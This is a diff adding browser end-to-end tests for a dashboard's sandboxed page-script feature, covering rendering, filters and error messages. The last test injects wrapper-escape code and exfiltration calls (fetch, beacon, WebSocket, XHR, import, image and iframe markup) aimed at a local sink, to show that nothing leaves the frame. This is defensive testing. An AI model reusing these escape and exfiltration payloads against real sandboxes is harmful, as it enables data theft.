@@ -1515,6 +1515,127 @@ await checkInEachBrowser('sandbox: the iframe cannot navigate itself away, and f
   sink.close();
 });
 
+// A dashboard with a page script (src/page_script_dom.js) in the frame of embedDashboard: the one tests/page_script.test.mjs renders
+const SALES_PAGE = readFileSync(path.join(ROOT, 'tests/fixtures/page_script/sales.html'), 'utf8');
+const mountScript = async (page, html) => {
+  await page.waitForFunction(() => window.mounted);
+  await page.evaluate((text) => window.mount(text), html);
+  return dashboardFrame(page);
+};
+const scriptText = (page, selector) => page.evaluate((one) => document.querySelector(one)?.textContent.trim().replace(/\s+/g, ' ') ?? null, selector);
+
+await checkInEachBrowser('page script · a loop fills a slot from one answer, again when a filter changes, and the outputs show the same', async () => {
+  const page = await open(context, `${url}/tests/e2e/pages/page_script_host.html`);
+  const filtered = SALES_PAGE.replace('<script-slot', '<value-filter dimension="channel" type="select" label="Channel"></value-filter><script-slot');
+  const frame = await mountScript(page, filtered);
+  await frame.waitForSelector('#by-measure bar-chart:nth-of-type(3)[data-state="ready"]');
+  await settle(frame);
+  const drawn = () => frame.evaluate(() => [...document.querySelectorAll('#by-measure bar-chart')].map((chart) => { const { series, xAxis } = chart.chart.getOption(); return [series.length, series[0].data.map((value) => value?.value ?? value), xAxis[0].data]; }));
+  assert.equal(await scriptText(frame, '#head'), 'Italy leads');
+  assert.equal(await scriptText(frame, '#by-measure p'), 'Italy makes 50% of €100.00.');
+  assert.deepEqual(await drawn(), [[1, [30, 50, 20], ['France', 'Italy', 'Spain']], [1, [4, 2, 9], ['France', 'Italy', 'Spain']], [1, [0.2, 0.1, 0.3], ['France', 'Italy', 'Spain']]]);
+  // The table and the filter ask; the three charts do not
+  assert.equal(await page.evaluate(() => window.asked.filter((spec) => spec.measures?.length).length), 1);
+  assert.equal(await frame.evaluate(() => getComputedStyle(document.getElementById('stock')).display !== 'none'), true);
+
+  step('a filter');
+  await frame.evaluate(() => { window.charts = [...document.querySelectorAll('#by-measure bar-chart')]; dashboard.filters.set('channel', 'Web'); });
+  await frame.waitForFunction(() => document.getElementById('head').textContent === 'France leads');
+  assert.equal(await frame.evaluate(() => getComputedStyle(document.getElementById('stock')).display), 'none');
+  await settle(frame);
+  assert.deepEqual((await drawn()).map(([, values]) => values), [[25, 5, 6], [2, 1, 4], [0.2, 0.1, 0.3]]);
+  assert.equal(await scriptText(frame, '#by-measure p'), 'France makes 69.4% of €36.00.');
+  // One more query, of the table
+  assert.equal(await page.evaluate(() => window.asked.filter((spec) => spec.measures?.length).length), 2);
+  assert.equal(await frame.evaluate(() => document.querySelectorAll('script').length === 0 || !document.querySelector('script[type="text/javascript"]')), true);
+  await frame.evaluate(() => dashboard.filters.set('channel', null));
+  await frame.waitForFunction(() => document.getElementById('head').textContent === 'Italy leads');
+
+  step('the outputs');
+  await frame.locator('.bic-outputs-bar [role="tab"]', { hasText: 'Email' }).click();
+  const panel = frame.locator('.bic-outputs-panel:not([hidden])');
+  await panel.locator('.bic-outputs-status').waitFor({ state: 'attached', timeout: 60000 });
+  assert.match(await panel.textContent(), /Italy: €50\.00/);
+  assert.equal(await panel.locator('.bic-outputs-errors').count(), 0);
+  assert.deepEqual(page.problems, []);
+  await page.close();
+});
+
+await checkInEachBrowser('page script · always run on the page as written; an error is said, and the page left as it was', async () => {
+  const page = await open(context, `${url}/tests/e2e/pages/page_script_host.html`);
+  const html = (script) => `<value-filter dimension="channel" label="Channel"></value-filter><h1 id="head">Sales</h1><p id="note">As written</p><script-slot id="slot"><p>Loading</p></script-slot><section id="stock"><h2>Stock</h2></section>
+    <bar-chart id="sales" title="By country" measure="revenue, orders" by="country"></bar-chart><script type="text/bi-page" reads="sales">${script}</script>`;
+  let frame = await mountScript(page, html("const top = page.rows('sales')[0].revenue; if (top === 30) { page.hide('stock'); page.title('sales', 'All'); page.text('note', 'All'); page.fill('slot', '<p>All</p>'); } "));
+  await frame.waitForFunction(() => document.getElementById('note').textContent === 'All');
+  assert.equal(await frame.evaluate(() => getComputedStyle(document.getElementById('stock')).display), 'none');
+  assert.equal(await frame.evaluate(() => document.getElementById('sales').title), 'All');
+  await frame.evaluate(() => dashboard.filters.set('channel', 'Web'));
+  await frame.waitForFunction(() => document.getElementById('note').textContent === 'As written');
+  assert.deepEqual(await frame.evaluate(() => [document.getElementById('note').textContent, document.getElementById('sales').getAttribute('title'), document.getElementById('slot').textContent, getComputedStyle(document.getElementById('stock')).display !== 'none']), ['As written', 'By country', 'Loading', true]);
+  for (const [script, message] of [
+    ['\nnull.x', /^The page script failed \(line 2\): TypeError/],
+    ['\nconst = 1', process.env.BROWSER === 'webkit' ? /^The page script failed: SyntaxError: this browser does not say where/ : /^The page script failed \(line 2\): SyntaxError/],
+    ['Date.now()', /is not available in a page script: use page\.date/],
+    ["page.text('note', 'changed'); page.hide('nope')", /no element of the page has this id/],
+    ["page.fill('slot', '<bar-chart from=\"sales\" measure=\"cost\" by=\"country\"></bar-chart>')", /"sales" did not load the measure "cost"/],
+    ["page.fill('slot', '<bar-chart measure=\"revenue\" by=\"country\"></bar-chart>')", /would ask a new query/],
+  ]) {
+    step(script);
+    frame = await mountScript(page, html(script));
+    await settle(frame);
+    await frame.waitForFunction(() => document.querySelector('#bic-page-script-error') || document.querySelector('#slot bar-chart')?.dataset.state === 'error');
+    const said = await frame.evaluate(() => document.querySelector('#bic-page-script-error')?.textContent ?? document.querySelector('#slot bar-chart').shadowRoot.textContent);
+    assert.match(said, message);
+    assert.equal(await scriptText(frame, '#note'), 'As written');
+  }
+  await page.close();
+});
+
+// The frame is what protects: a page script that gets out of its wrapper (an unbalanced brace) is a script of the
+// page, and reaches no more than one. Counted by a server that would receive what leaves
+await checkInEachBrowser('page script · in the frame, nothing it writes or runs leaves', async () => {
+  const received = [];
+  const sink = createServer((request, response) => { received.push(request.url); response.end(); });
+  await new Promise((resolve) => sink.listen(0, '127.0.0.1', resolve));
+  const address = `http://127.0.0.1:${sink.address().port}/`;
+  const page = await open(context, `${url}/tests/e2e/pages/page_script_host.html`);
+  await page.evaluate((to) => fetch(`${to}?control`, { mode: 'no-cors' }), address);
+  assert.deepEqual(received, ['/?control']);
+  const html = (script) => `<h1 id="head">Sales</h1><script-slot id="slot"></script-slot><bar-chart id="sales" measure="revenue" by="country"></bar-chart><script type="text/bi-page" reads="sales">${script}</script>`;
+  // By the names of the page, which a script does not see
+  let frame = await mountScript(page, html("page.text('head', [typeof fetch, typeof document, typeof window, typeof self, typeof top, typeof parent, typeof globalThis, typeof navigator, typeof location, typeof XMLHttpRequest, typeof WebSocket, typeof Image, typeof eval, typeof Function, typeof setTimeout, typeof localStorage, typeof dashboard].filter((type) => type !== 'undefined').join() || 'none')"));
+  await frame.waitForFunction(() => document.getElementById('head').textContent !== 'Sales');
+  assert.equal(await scriptText(frame, '#head'), 'none');
+  // By what it writes
+  // (a style is written: the policy of the frame refuses its address)
+  await mountScript(page, html(`page.fill('slot', ${JSON.stringify(`<p style="background:url(${address}?css)">x</p>`)})`));
+  await page.waitForTimeout(700);
+  for (const markup of [`<img src="${address}?img">`, `<svg><image href="${address}?svg"></image></svg>`, `<iframe src="${address}?frame"></iframe>`, `<link rel="prefetch" href="${address}?link">`, `<p onclick="x">x</p>`]) {
+    frame = await mountScript(page, html(`page.fill('slot', ${JSON.stringify(markup)})`));
+    await frame.waitForSelector('#bic-page-script-error');
+    assert.equal(await frame.evaluate(() => document.getElementById('slot').childNodes.length), 0, markup);
+  }
+  // Out of its wrapper
+  const out = (code) => html(`}); } finally {} }); })); console.log('escaped'); ${code}; ((function () { return (function () { const __back = [], __ops = [], page = 0, __date = 0, __math = 0; try { (function () {`);
+  let escaped = 0;
+  page.on('console', (message) => { escaped += message.text() === 'escaped' ? 1 : 0; });
+  for (const code of [
+    `fetch('${address}?fetch').catch(() => {}); new Image().src = '${address}?image'; navigator.sendBeacon?.('${address}?beacon'); try { new WebSocket('${address.replace('http', 'ws')}?socket'); } catch {}`,
+    `const x = new XMLHttpRequest(); x.open('GET', '${address}?xhr'); x.send(); document.body.insertAdjacentHTML('beforeend', '<img src="${address}?html">')`,
+    `const a = document.createElement('a'); a.href = '${address}?link'; document.body.append(a); a.click()`,
+    `location.href = '${address}?location'`,
+    `try { top.location.href = '${address}?top'; } catch {}`,
+    `import('${address}?import').catch(() => {})`,
+  ]) {
+    await mountScript(page, out(code));
+    await page.waitForTimeout(700);
+  }
+  assert.ok(escaped >= 6, `${escaped} scripts got out of their wrapper: the attacks did run`);
+  assert.deepEqual(received, ['/?control']);
+  sink.close();
+  await page.close();
+});
+
 // What a score card shows, read in its shadow root
 const scoreCard = (frame, id) => frame.evaluate((cardId) => {
   const element = document.getElementById(cardId);
